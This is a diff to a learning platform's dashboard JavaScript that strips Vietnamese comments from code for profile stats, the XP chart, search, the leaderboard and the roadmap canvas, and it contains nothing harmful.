     var c = (window.enrolledCourses || []).filter(function (x) { return x.id === courseId; })[0];
     return (c && c.icon) || '📘';
@@ -1640,10 +1461,6 @@ function skSkillToggle(row) {
     fetch('/api/stats/xp-by-course')
       .then(function (r) { return r.json(); })
       .then(function (d) {
-        // Backend trả { ok, xp_by_course: [{courseId, xp}] } — không phải
-        // `subjects`, và mỗi phần tử KHÔNG có `title`. Đọc sai nên biểu đồ XP ở
-        // trang Cá nhân lúc nào cũng báo "Chưa có XP nào". Lấy tên khóa từ
-        // window.courses (main.js đã nạp), thiếu thì dùng mã khóa.
         var raw = (d && (d.xp_by_course || d.subjects)) || [];
         var subjects = raw.map(function (s) {
           var meta = (window.courses || []).filter(function (c) { return c.id === s.courseId; })[0] || {};
@@ -1653,7 +1470,6 @@ function skSkillToggle(row) {
           container.innerHTML = '<div class="prof-empty">Chưa có XP nào — hoàn thành bài học để tích lũy.</div>';
           return;
         }
-        // Thang đo: max XP làm tròn lên bội 100 để bar tỉ lệ hợp lý
         var maxXp = Math.max.apply(null, subjects.map(function (s) { return s.xp; }));
         var scale = Math.max(100, Math.ceil(maxXp / 100) * 100);
         container.innerHTML = subjects.map(function (s) {
@@ -1668,7 +1484,6 @@ function skSkillToggle(row) {
             + '<span class="prof-xp-row-val">' + s.xp + ' XP</span>'
             + '</div>';
         }).join('');
-        /* animate bars after paint */
         requestAnimationFrame(function () {
           container.querySelectorAll('.prof-xp-bar-fill').forEach(function (bar) {
             bar.style.width = bar.getAttribute('data-pct') + '%';
@@ -1693,33 +1508,23 @@ function skSkillToggle(row) {
   };
 
   function _loadProfile() {
-    // Tên & email: lấy từ data đã load sẵn trong settings
     var name = (document.getElementById('chip-name') || {}).textContent || '—';
     var email = (document.getElementById('settings-profile-email') || {}).textContent || '—';
     _set('prof-name', name === '—' ? (document.getElementById('udh-name') || {}).textContent || '—' : name);
     _set('prof-email', email);
 
-    // Số khóa đang học
     _set('prof-enrolled', enrolledCourses ? enrolledCourses.length : '—');
 
-    // prof-streak: lấy trực tiếp từ /api/stats thay vì scrape DOM (không tồn tại)
     fetch('/api/stats')
       .then(function (r) { return r.json(); })
-      // /stats trả `streak`, không phải `streakDays` — đọc sai nên ô "Chuỗi
-      // ngày học" ở trang Cá nhân trống trơn (undefined) suốt.
       .then(function (d) { _set('prof-streak', d.streak != null ? d.streak : (d.streakDays || 0)); })
-      .catch(function () { /* giữ nguyên '—' nếu lỗi */ });
+      .catch(function () { });
 
-    // prof-done: cộng completedLessons từ enrolledCourses đã có sẵn, không gọi thêm API
     var totalDone = (enrolledCourses || []).reduce(function (sum, c) {
       return sum + (c.completedLessons || 0);
     }, 0);
     _set('prof-done', totalDone);
 
-    // Thành tích: đếm thật từ API /api/achievements.
-    // /achievements trả { ok, achievements: [{…, unlocked}] } — KHÔNG có
-    // unlockedCount/totalCount, nên điều kiện cũ không bao giờ đúng và ô
-    // "Thành tích đạt được" đứng nguyên ở "—". Tự đếm từ mảng.
     fetch('/api/achievements')
       .then(function (r) { return r.json(); })
       .then(function (d) {
@@ -1728,11 +1533,8 @@ function skSkillToggle(row) {
         var unlocked = list.filter(function (a) { return a.unlocked || a.earned || a.achieved; }).length;
         _set('prof-achievements', unlocked + '/' + list.length);
       })
-      .catch(function () { /* giữ nguyên '—' nếu lỗi */ });
+      .catch(function () { });
 
-    // Kỹ năng: đếm thật từ API /api/skills (trước đây scrape #sk-grid,
-    // chỉ có sau khi user mở trang Kỹ năng nên thường trống).
-    // Dùng chung bộ chuyển đổi với trang Kỹ năng — /skills trả mảng phẳng.
     fetch('/api/skills')
       .then(function (r) { return r.json(); })
       .then(function (d) {
@@ -1742,15 +1544,12 @@ function skSkillToggle(row) {
         });
         _set('prof-skills', total);
       })
-      .catch(function () { /* giữ nguyên '—' nếu lỗi */ });
+      .catch(function () { });
 
-    // Khóa học đang học: render từ enrolledCourses
     _renderProfCourses();
 
-    // XP chart
     _renderXPChart();
 
-    // Forum posts của user
     _renderProfPosts();
   }
 
@@ -1779,15 +1578,11 @@ function skSkillToggle(row) {
     }).join('');
   }
 
-  /* ── Forum posts của user trên profile ── */
   function _renderProfPosts() {
     var list = document.getElementById('prof-post-list');
     if (!list) return;
     list.innerHTML = '<div class="prof-empty">Đang tải...</div>';
 
-    // Bài của chính user hiện tại, lấy từ DB (server tự lọc theo session).
-    // Dùng window.forumApi/forumShared — forumApi gốc nằm ở IIFE diễn đàn,
-    // gọi trực tiếp ở đây là ReferenceError khiến ô này kẹt "Đang tải...".
     var fs = window.forumShared;
     window.forumApi.getPosts({ mine: true }).then(function (res) {
       var myPosts = ((res && res.posts) || []).map(fs.apiPostToUi);
@@ -1822,9 +1617,6 @@ function skSkillToggle(row) {
   }
 })();
 
-/* ═══════════════════════════════════════════════════════
-   Search bars — Dashboard, Roadmap, Skills, Forum
-   ═══════════════════════════════════════════════════════ */
 function _sbToggleClear(clearId, val) {
   var btn = document.getElementById(clearId);
   if (btn) btn.style.display = val ? 'flex' : 'none';
@@ -1898,7 +1690,6 @@ var _forumTextQ = '';
 function forumSearch(val) {
   _sbToggleClear('forum-search-clear', val);
   _forumTextQ = val.trim().toLowerCase();
-  // renderPosts nằm trong IIFE diễn đàn — gọi qua window (xem forumRenderPosts)
   if (typeof window.forumRenderPosts === 'function') window.forumRenderPosts();
 }
 
@@ -1907,9 +1698,6 @@ function forumClearSearch() {
   if (el) { el.value = ''; forumSearch(''); el.focus(); }
 }
 
-/* ═══════════════════════════════════════════════════════
-   Popup nhắc giữ chuỗi học
-   ═══════════════════════════════════════════════════════ */
 (function () {
   function streakShouldShow() {
     return new URLSearchParams(window.location.search).get('streak') === '1';
@@ -1964,17 +1752,12 @@ function forumClearSearch() {
   }
 })();
 
-/* ═══════════════════════════════════════════════════════
-   Dashboard redesign — Leaderboard + Mini Roadmap Canvas
-   (Thêm bởi patch ngày 2026-06-17, KHÔNG xoá các block phía trên)
-   ═══════════════════════════════════════════════════════ */
 (function () {
   var _currentLbType = 'weekly';
   var _lbLoaded = { weekly: false, streak: false, friends: false };
   var _lbData = { weekly: null, streak: null, friends: null };
   var _miniRmLoaded = false;
 
-  /* ─── Leaderboard ─── */
   function escHtml(s) {
     return String(s == null ? '' : s)
       .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
@@ -2004,7 +1787,6 @@ function forumClearSearch() {
         if (data.entries[i].id && meInfo.id && data.entries[i].id === meInfo.id) {
           inTop = true; break;
         }
-        // mock friends không có id thật, fallback so sánh name + value
         if (data.type === 'friends' && data.entries[i].name === meInfo.name
           && data.entries[i].value === meInfo.value) {
           inTop = true; break;
@@ -2074,7 +1856,6 @@ function forumClearSearch() {
     list.innerHTML = '<li class="lb-skel">Đang tải bảng xếp hạng…</li>';
     if (me) me.hidden = true;
 
-    // Cache hit
     if (_lbLoaded[type] && _lbData[type]) {
       renderLeaderboard(_lbData[type]);
       return;
@@ -2096,7 +1877,6 @@ function forumClearSearch() {
       });
   }
 
-  // Expose to window for inline onclick
   window.setLbTab = function (type, btn) {
     var tabs = document.querySelectorAll('.lb-tab');
     tabs.forEach(function (t) {
@@ -2107,7 +1887,6 @@ function forumClearSearch() {
     loadLeaderboard(type);
   };
 
-  // Khởi tạo listener cho các nút tab (dùng delegation để tránh phải gọi lại)
   document.addEventListener('click', function (e) {
     var btn = e.target.closest && e.target.closest('.lb-tab');
     if (!btn) return;
@@ -2116,8 +1895,6 @@ function forumClearSearch() {
     window.setLbTab(type, btn);
   });
 
-  /* ─── Mini roadmap canvas ─── */
-  // Vẽ zigzag 6 node trong 1 canvas cố định (height 420, width theo container)
   var POSITIONS = [
     { x: 28, y: 14 },
     { x: 72, y: 28 },
@@ -2149,7 +1926,6 @@ function forumClearSearch() {
       return;
     }
 
-    // Pad thêm "khoá học tiếp theo" nếu có enrolled ít hơn 6
     var nodes = courses.slice(0, 6);
     var svgW = canvas.clientWidth || 320;
     var svgH = canvas.clientHeight || 420;
@@ -2159,14 +1935,12 @@ function forumClearSearch() {
       var a = POSITIONS[i], b = POSITIONS[i + 1];
       var x1 = (a.x / 100) * svgW, y1 = (a.y / 100) * svgH;
       var x2 = (b.x / 100) * svgW, y2 = (b.y / 100) * svgH;
-      // Đường cong Bezier đơn giản
       var midX = (x1 + x2) / 2;
       var path = 'M ' + x1 + ' ' + y1 + ' C ' + midX + ' ' + y1 + ', ' + midX + ' ' + y2 + ', ' + x2 + ' ' + y2;
       var isActive = classifyNode(nodes[i]) === 'done' || classifyNode(nodes[i]) === 'current';
       svgPaths += '<path id="mini-rm-path-' + i + '" class="mini-rm-arrow ' + (isActive ? 'mini-rm-arrow--solid' : '') + '" d="' + path + '"></path>';
     }
 
-    // Truck animation: chạy từ current node đến next node. Tìm index current.
     var currentIdx = -1;
     nodes.forEach(function (c, i) {
       if (classifyNode(c) === 'current') currentIdx = i;
@@ -2210,7 +1984,6 @@ function forumClearSearch() {
   }
 
   function loadMiniRoadmap() {
-    // Nếu main.js đã load enrolledCourses → render luôn
     if (window.enrolledCourses && window.enrolledCourses.length) {
       renderMiniCanvas(window.enrolledCourses);
       _miniRmLoaded = true;
@@ -2219,18 +1992,15 @@ function forumClearSearch() {
     if (_miniRmLoaded) return;
     _miniRmLoaded = true;
 
-    // 1) Ưu tiên dùng cache enrolledCourses của main.js
     if (window.enrolledCourses && window.enrolledCourses.length) {
       renderMiniCanvas(window.enrolledCourses);
       return;
     }
 
-    // 2) Fallback fetch /api/enrolled
     fetch(API + '/enrolled')
       .then(function (r) { return r.ok ? r.json() : []; })
       .then(function (data) {
         renderMiniCanvas(data || []);
-        // Watch: main.js may load enrolledCourses sau → re-render khi có
         var tries = 0;
         var iv = setInterval(function () {
           tries++;
@@ -2247,28 +2017,22 @@ function forumClearSearch() {
       });
   }
 
-  /* ─── Hook vào navigate() để re-render khi quay lại dashboard ─── */
-  // Lưu navigate gốc (nếu có) rồi bọc
   document.addEventListener('DOMContentLoaded', function () {
-    // Bỏ qua nếu không có hàm navigate (không phải trang dashboard)
     if (typeof window.navigate !== 'function') return;
 
     var _origNav = window.navigate;
-    if (_origNav.__hookedDashboard) return; // tránh hook 2 lần
+    if (_origNav.__hookedDashboard) return;
     window.navigate = function (page) {
       _origNav(page);
       if (page === 'dashboard') {
         loadLeaderboard('weekly');
-        // Vẽ lại canvas với kích thước mới (nếu main.js đã load enrolledCourses)
         if (window.enrolledCourses && window.enrolledCourses.length) {
-          // Defer để DOM ổn định
           setTimeout(function () { loadMiniRoadmap(); }, 50);
         }
       }
     };
     window.navigate.__hookedDashboard = true;
 
-    // Lần đầu load
     setTimeout(function () {
       loadLeaderboard('weekly');
       loadMiniRoadmap();
